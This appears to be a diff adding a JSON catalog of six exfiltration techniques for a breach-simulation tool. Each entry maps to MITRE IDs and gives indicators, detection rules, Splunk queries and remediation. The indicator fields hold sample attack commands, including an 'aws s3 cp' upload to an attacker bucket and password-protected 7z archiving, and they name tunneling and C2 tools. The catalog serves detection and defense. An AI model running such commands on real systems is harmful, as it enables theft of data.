@@ -1,0 +1,252 @@
+{
+  "tactic": "Exfiltration",
+  "tactic_id": "TA0010",
+  "attacks": [
+    {
+      "id": "BSIM-EXF-001",
+      "name": "Data Exfiltration via DNS Tunneling",
+      "description": "Encodes data as subdomain labels of DNS queries to an attacker-controlled domain, bypassing most security controls that allow outbound DNS traffic. Tools: dnscat2, Iodine.",
+      "mitre_technique": "T1048.003",
+      "mitre_technique_name": "Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol",
+      "severity": "high",
+      "kill_chain_phase": "exfiltration",
+      "attack_vector": "network",
+      "indicators": {
+        "file_types": [],
+        "network": ["High volume of DNS TXT or NULL queries to single domain", "DNS queries with abnormally long subdomains (>50 chars)", "Regular interval DNS queries"],
+        "process": ["dnscat2 client", "iodine client", "Custom DNS tunneling tools"],
+        "registry": [],
+        "event_ids": []
+      },
+      "prevention_controls": {
+        "email_gateway": {"capability": null, "effectiveness": 0},
+        "firewall": {"capability": "dns_filtering", "effectiveness": 75},
+        "endpoint_av": {"capability": null, "effectiveness": 0},
+        "waf": {"capability": null, "effectiveness": 0}
+      },
+      "detection_controls": {
+        "siem": {"rule": "DNS queries with >40 char subdomains or high volume TXT queries", "effectiveness": 80},
+        "edr": {"rule": "DNS tunneling tool behavior detected", "effectiveness": 65},
+        "ndr": {"rule": "Anomalous DNS traffic — long query names, high entropy subdomains", "effectiveness": 90}
+      },
+      "remediation": {
+        "immediate": [
+          "Deploy DNS Security solution (Infoblox, Cisco Umbrella) with tunneling detection",
+          "Block direct outbound DNS (UDP/TCP 53) — force all DNS through corporate resolver",
+          "Alert on DNS queries with subdomain length > 40 characters"
+        ],
+        "vendor_specific": {
+          "Splunk": "Alert: `sourcetype=dns | eval subdomain_len=len(query) | where subdomain_len > 50 | stats count by query | where count > 100`",
+          "Palo Alto": "Enable DNS Security subscription for tunneling detection",
+          "Cisco Umbrella": "Enable DNS tunneling detection in security settings",
+          "Elastic": "Detection rule: 'Potential DNS Tunneling via Iodine'"
+        }
+      }
+    },
+    {
+      "id": "BSIM-EXF-002",
+      "name": "Exfiltration to Cloud Storage (S3/OneDrive)",
+      "description": "Uploads collected data to legitimate cloud storage services (S3, OneDrive, Dropbox, Mega.nz) that are typically allowed by corporate proxy, making exfiltration blend with normal traffic.",
+      "mitre_technique": "T1567.002",
+      "mitre_technique_name": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+      "severity": "high",
+      "kill_chain_phase": "exfiltration",
+      "attack_vector": "network",
+      "indicators": {
+        "file_types": [".zip", ".7z", ".tar.gz"],
+        "network": ["Large HTTPS POST to S3/OneDrive endpoint", "AWS CLI upload from corporate network", "Compressed archive upload to cloud storage"],
+        "process": ["aws s3 cp largefile s3://attacker-bucket", "rclone to cloud storage", "OneDrive sync of sensitive files"],
+        "registry": [],
+        "event_ids": []
+      },
+      "prevention_controls": {
+        "email_gateway": {"capability": null, "effectiveness": 0},
+        "firewall": {"capability": "url_filtering", "effectiveness": 55},
+        "endpoint_av": {"capability": null, "effectiveness": 0},
+        "waf": {"capability": null, "effectiveness": 0}
+      },
+      "detection_controls": {
+        "siem": {"rule": "Large upload to unauthorized cloud storage service", "effectiveness": 70},
+        "edr": {"rule": "Cloud upload tool with large data transfer detected", "effectiveness": 65},
+        "ndr": {"rule": "Large outbound HTTPS transfer to cloud storage endpoint", "effectiveness": 80}
+      },
+      "remediation": {
+        "immediate": [
+          "Implement CASB (Cloud Access Security Broker) to monitor and block unauthorized cloud uploads",
+          "Enable SSL inspection for cloud storage traffic",
+          "Whitelist only approved cloud services; block unauthorized storage providers"
+        ],
+        "vendor_specific": {
+          "Splunk": "Alert: `sourcetype=proxy dest=*.s3.amazonaws.com OR *.onedrive.com bytes_out > 10000000`",
+          "Palo Alto Prisma": "Enable CASB policies blocking uploads to non-corporate cloud storage",
+          "Zscaler": "Enable Cloud App Control to block uploads to unsanctioned S3 buckets",
+          "Microsoft Defender for Cloud Apps": "Block upload to personal OneDrive vs corporate tenant"
+        }
+      }
+    },
+    {
+      "id": "BSIM-EXF-003",
+      "name": "HTTPS C2 Channel Data Exfiltration",
+      "description": "Exfiltrates data by encoding it in HTTPS POST requests to attacker C2 infrastructure. Legitimate TLS certificate and CDN fronting make traffic appear normal.",
+      "mitre_technique": "T1041",
+      "mitre_technique_name": "Exfiltration Over C2 Channel",
+      "severity": "high",
+      "kill_chain_phase": "exfiltration",
+      "attack_vector": "network",
+      "indicators": {
+        "file_types": [],
+        "network": ["Regular periodic HTTPS connections to single external host", "Large POST bodies to C2 domain", "Domain fronting via CDN"],
+        "process": ["Cobalt Strike beacon exfil", "Metasploit meterpreter staging"],
+        "registry": [],
+        "event_ids": [3]
+      },
+      "prevention_controls": {
+        "email_gateway": {"capability": null, "effectiveness": 0},
+        "firewall": {"capability": "ssl_inspection", "effectiveness": 70},
+        "endpoint_av": {"capability": "network_protection", "effectiveness": 60},
+        "waf": {"capability": null, "effectiveness": 0}
+      },
+      "detection_controls": {
+        "siem": {"rule": "Regular-interval HTTPS connections with consistent byte sizes (beacon pattern)", "effectiveness": 70},
+        "edr": {"rule": "C2 beacon pattern from process on endpoint", "effectiveness": 85},
+        "ndr": {"rule": "Periodic beacon traffic pattern to external IP or domain", "effectiveness": 85}
+      },
+      "remediation": {
+        "immediate": [
+          "Implement SSL/TLS inspection for all outbound traffic",
+          "Deploy NDR/NTA with C2 beacon pattern detection",
+          "Block Cobalt Strike C2 domain patterns via threat intelligence feeds"
+        ],
+        "vendor_specific": {
+          "Splunk": "Alert: `sourcetype=proxy | bucket _time span=1m | stats count by dest_host | where count BETWEEN 1 AND 5 | stats stdev(count) by dest_host | where stdev < 0.5`",
+          "Palo Alto": "Enable Cortex XDR C2 detection with WildFire analysis",
+          "CrowdStrike": "Falcon Network Containment + 'C2 Communication' prevention",
+          "Darktrace": "AI beacon detection via 'Repeated anomalous connections' model breach"
+        }
+      }
+    },
+    {
+      "id": "BSIM-EXF-004",
+      "name": "Email-Based Exfiltration via Auto-Forwarding Rules",
+      "description": "Creates auto-forwarding rules in a compromised mailbox to silently forward all incoming emails (or specific keyword-filtered emails) to an external attacker-controlled address.",
+      "mitre_technique": "T1114.003",
+      "mitre_technique_name": "Email Collection: Email Forwarding Rule",
+      "severity": "high",
+      "kill_chain_phase": "exfiltration",
+      "attack_vector": "email",
+      "indicators": {
+        "file_types": [],
+        "network": ["Email forwarding rule created to external domain"],
+        "process": ["Exchange PowerShell New-InboxRule", "OWA auto-forward configuration"],
+        "registry": [],
+        "event_ids": []
+      },
+      "prevention_controls": {
+        "email_gateway": {"capability": "outbound_filtering", "effectiveness": 70},
+        "firewall": {"capability": null, "effectiveness": 0},
+        "endpoint_av": {"capability": null, "effectiveness": 0},
+        "waf": {"capability": null, "effectiveness": 0}
+      },
+      "detection_controls": {
+        "siem": {"rule": "Auto-forwarding rule created to external domain in Office 365 audit log", "effectiveness": 85},
+        "edr": {"rule": null, "effectiveness": 0},
+        "ndr": {"rule": null, "effectiveness": 0}
+      },
+      "remediation": {
+        "immediate": [
+          "Block external email auto-forwarding via Exchange transport rule",
+          "Alert on inbox rule creation forwarding to external domain",
+          "Enable Microsoft 365 Unified Audit Log with alert for forwarding rule creation"
+        ],
+        "vendor_specific": {
+          "Splunk": "Alert: `sourcetype=o365:management:activity Operation=Set-InboxRule | spath ForwardTo | where ForwardTo NOT LIKE '*@company.com'`",
+          "Microsoft Defender for Office 365": "Built-in alert: 'Suspicious Email Forwarding Activity'",
+          "Microsoft Sentinel": "Analytic rule: 'Mail redirect via ExO transport rule'",
+          "Proofpoint": "Enable TRAP detection for auto-forwarding rules to suspicious domains"
+        }
+      }
+    },
+    {
+      "id": "BSIM-EXF-005",
+      "name": "Physical Exfiltration via USB Drive",
+      "description": "Copies sensitive data to a USB drive or removable media for physical exfiltration from the facility. Bypasses all network-based security controls.",
+      "mitre_technique": "T1052.001",
+      "mitre_technique_name": "Exfiltration Over Physical Medium: Exfiltration over USB",
+      "severity": "high",
+      "kill_chain_phase": "exfiltration",
+      "attack_vector": "physical",
+      "indicators": {
+        "file_types": [],
+        "network": [],
+        "process": ["USB device connected", "Mass file copy to removable drive", "xcopy to E: F: drives"],
+        "registry": ["HKLM\\SYSTEM\\CurrentControlSet\\Enum\\USB new device"],
+        "event_ids": [6416, 4663, 4660]
+      },
+      "prevention_controls": {
+        "email_gateway": {"capability": null, "effectiveness": 0},
+        "firewall": {"capability": null, "effectiveness": 0},
+        "endpoint_av": {"capability": "device_control", "effectiveness": 85},
+        "waf": {"capability": null, "effectiveness": 0}
+      },
+      "detection_controls": {
+        "siem": {"rule": "USB device connected followed by mass file copy (EventID 6416 + 4663)", "effectiveness": 80},
+        "edr": {"rule": "USB device insertion with file copy activity", "effectiveness": 85},
+        "ndr": {"rule": null, "effectiveness": 0}
+      },
+      "remediation": {
+        "immediate": [
+          "Enable Device Control via Group Policy or EDR to block unauthorized USB devices",
+          "Whitelist approved USB devices by hardware ID",
+          "Alert on mass file copy to removable media"
+        ],
+        "vendor_specific": {
+          "Splunk": "Alert: `sourcetype=WinEventLog EventCode=6416 | join host [search EventCode=4663 | bucket _time span=5m | stats count by host | where count > 100]`",
+          "CrowdStrike": "Enable Device Control policies to block unauthorized USB storage",
+          "Symantec DLP": "Deploy DLP with USB device control and content inspection",
+          "Microsoft Intune": "Enable Device Restrictions policy blocking removable storage"
+        }
+      }
+    },
+    {
+      "id": "BSIM-EXF-006",
+      "name": "Compressed Archive Creation and Staged Exfiltration",
+      "description": "Compresses collected data into password-protected archives (7z, ZIP) before exfiltration to reduce transfer size, evade content inspection, and ensure data integrity.",
+      "mitre_technique": "T1560.001",
+      "mitre_technique_name": "Archive Collected Data: Archive via Utility",
+      "severity": "medium",
+      "kill_chain_phase": "exfiltration",
+      "attack_vector": "endpoint",
+      "indicators": {
+        "file_types": [".7z", ".zip", ".tar.gz", ".rar"],
+        "network": [],
+        "process": ["7z.exe a -p password archive.7z *.docx", "WinRAR command-line archiving"],
+        "registry": [],
+        "event_ids": [4688, 1, 11]
+      },
+      "prevention_controls": {
+        "email_gateway": {"capability": "archive_scanning", "effectiveness": 65},
+        "firewall": {"capability": null, "effectiveness": 0},
+        "endpoint_av": {"capability": null, "effectiveness": 0},
+        "waf": {"capability": null, "effectiveness": 0}
+      },
+      "detection_controls": {
+        "siem": {"rule": "Large archive creation from sensitive file directories", "effectiveness": 70},
+        "edr": {"rule": "Archive tool processing sensitive file types", "effectiveness": 65},
+        "ndr": {"rule": "Large encrypted archive transfer over network", "effectiveness": 60}
+      },
+      "remediation": {
+        "immediate": [
+          "Alert on 7z/zip creation with password flag from command line",
+          "Monitor creation of large archives in temp/staging directories",
+          "Block password-protected archive transfers at email gateway"
+        ],
+        "vendor_specific": {
+          "Splunk": "Alert: `sourcetype=Sysmon EventCode=1 Image=*7z.exe* CommandLine=*-p*`",
+          "CrowdStrike": "Enable 'Data Staging' and 'Archive Creation' behavioral detections",
+          "Palo Alto": "Enable threat prevention for password-protected archive uploads",
+          "Microsoft Defender": "DLP policy: block send of password-protected archives containing sensitive content"
+        }
+      }
+    }
+  ]
+}
